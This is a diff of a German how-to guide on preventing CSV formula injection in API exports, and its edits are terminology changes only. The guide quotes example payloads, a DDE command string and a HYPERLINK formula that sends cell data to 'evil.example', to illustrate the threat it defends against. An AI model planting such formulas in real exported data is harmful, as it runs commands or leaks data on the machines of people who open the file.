@@ -1,8 +1,8 @@
 # How-to: CSV-/Tabellenkalkulations-Formel-Injection beim Export verhindern
 
-Wenn Ihre API benutzergelieferte Daten als CSV exportiert, liegt die Gefahr nicht auf Ihrem Server — sie liegt in der **Tabellenkalkulation des Empfängers**. Excel, Google Sheets und LibreOffice behandeln eine Zelle, deren Text mit `=`, `+`, `-`, `@`, einem Tabulator (`\t`) oder einem Wagenrücklauf (`\r`) beginnt, als **Formel**. Ein Angreifer, der eine Zeichenkette wie `=cmd|'/c calc'!A0` oder `=HYPERLINK("https://evil.example/?"&A1)` in Ihre Datenbank bekommt, kann damit einen Befehl ausführen lassen (über DDE) oder die Zeile exfiltrieren, sobald ein Administrator die exportierte Datei öffnet.
+Wenn Ihre API benutzergelieferte Daten als CSV exportiert, liegt die Gefahr nicht auf Ihrem Server — sie liegt in der **Tabellenkalkulation des Empfängers**. Excel, Google Sheets und LibreOffice behandeln eine Zelle, deren Text mit `=`, `+`, `-`, `@`, einem Tabulator (`\t`) oder einem Wagenrücklauf (`\r`) beginnt, als **Formel**. Ein Angreifer, der einen String wie `=cmd|'/c calc'!A0` oder `=HYPERLINK("https://evil.example/?"&A1)` in Ihre Datenbank bekommt, kann damit einen Befehl ausführen lassen (über DDE) oder die Zeile exfiltrieren, sobald ein Administrator die exportierte Datei öffnet.
 
-Dies ist **CSV-Injection** (auch Formel-Injection genannt). Es ist ein *Ausgabe-Kodierungs*-Problem an der Exportgrenze — zu unterscheiden von [SQL-Injection](sql-injection.md) (ein Abfrageproblem) und von [CSV-Massenimport](csv-bulk-import.md) (ein Eingabeproblem).
+Dies ist **CSV-Injection** (auch Formel-Injection genannt). Es ist ein *Ausgabe-Kodierungs*-Problem an der Exportgrenze — zu unterscheiden von [SQL-Injection](sql-injection.md) (ein Abfrageproblem) und von [CSV-Bulk-Import](csv-bulk-import.md) (ein Eingabeproblem).
 
 **Voraussetzung**: Sie haben einen Endpunkt, der Zeilen als CSV zurückgibt.
 
@@ -49,7 +49,7 @@ function neutralizeCsvCell(string $value): string
 }
 ```
 
-Der `!is_numeric()`-Schutz ist der Teil, den die meisten Implementierungen falsch machen: Wird jedem `-`/`+` blind ein Präfix vorangestellt, wird aus der legitimen Zahl `-50` der Text `'-50`, und Summen in der Tabelle des Empfängers stimmen nicht mehr. Zahlen passieren unverändert; nur formelförmigen Zeichenketten wird ein `'` vorangestellt.
+Der `!is_numeric()`-Schutz ist der Teil, den die meisten Implementierungen falsch machen: Wird jedem `-`/`+` blind ein Präfix vorangestellt, wird aus der legitimen Zahl `-50` der Text `'-50`, und Summen in der Tabelle des Empfängers stimmen nicht mehr. Zahlen passieren unverändert; nur formelförmigen Strings wird ein `'` vorangestellt.
 
 ---
 
@@ -151,7 +151,7 @@ Halten Sie die Neutralisierung in der Exportschicht (eine kleine `CsvWriter`-Kla
 
 ### V-07 — `Content-Disposition`-Dateiname-Header-Injection ✅ SAFE
 
-**Risiko**: Ein benutzergesteuerter Exportname, der `\r\n` enthält, schleust zusätzliche Antwort-Header ein.
+**Risiko**: Ein benutzergesteuerter Exportname, der `\r\n` enthält, schleust zusätzliche Response-Header ein.
 **Befund**: SAFE — der Dateiname wird durch `preg_replace('/[\r\n"]/', '', ...)` geleitet, bevor er in den Header gesetzt wird.
 
 ---
@@ -198,6 +198,6 @@ Halten Sie die Neutralisierung in der Exportschicht (eine kleine `CsvWriter`-Kla
 
 ## Verwandte Anleitungen
 
-- [CSV-Massenimport](csv-bulk-import.md) — die Eingabeseite (Teilerfolg, Duplikaterkennung)
+- [CSV-Bulk-Import](csv-bulk-import.md) — die Eingabeseite (Teilerfolg, Duplikaterkennung)
 - [Datenexport-API](data-export-api.md) — asynchroner token-geschützter Export-Ablauf
 - [SQL-Injection-Abwehr](sql-injection.md) — die abfrageseitige Injection-Klasse
